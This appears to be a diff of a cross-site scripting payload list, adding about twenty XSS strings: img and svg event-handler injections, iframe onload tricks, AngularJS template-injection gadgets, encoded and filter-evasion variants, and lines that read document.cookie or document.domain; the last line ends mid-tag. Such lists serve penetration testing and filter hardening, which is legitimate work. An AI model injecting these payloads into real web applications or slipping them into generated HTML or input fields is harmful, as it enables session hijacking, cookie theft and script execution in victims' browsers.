@@ -1,1 +1,20 @@
-<script>alert</script><img src=x onerror=alert(1)>
+<img src="x" onerror="alert(&quot;xss&quot;)">
+<iframe><iframe><iframe onload="setTimeout(/alert(1)/.source)"></iframe>
+</span><img src=1 onerror=alert(1) /><span>
+"><img src=x onerror=prompt(document.domain)>
+"><img src=a onerror=alert(1)>123@sdf.com
+"><img src="x" onerror="alert(document.cookie)">
+{{$on.constructor('alert(1)')()}}
+{{constructor.constructor('alert(1)')()}}
+><?Title/</Style/</Textarea/</Noscript><Body/OnPageShow=(confirm)(1)
+<svg/onload=prompt(document.domain)><svg/onload=prompt(document.cookie)>
+<button ‘="" onclick="alert(1)//"> */ alert(1)//</button>
+" onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+<a href="" onmousedown="var name = '&#39;;alert(1)//'; alert('smthg')">Link</a>
+<svg/OnLoad="`${prompt``}`">
+1'"><img/src/onerror=.1|alert``>
+<svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+<svg onload\r\n=$.globalEval("al"+"ert()");>
+<img src=x onerror="alert('Pop-up window via stored XSS');"
+ "/></a></><img src=1.gif onerror=alert(1);>
+<IMG SRC="x"
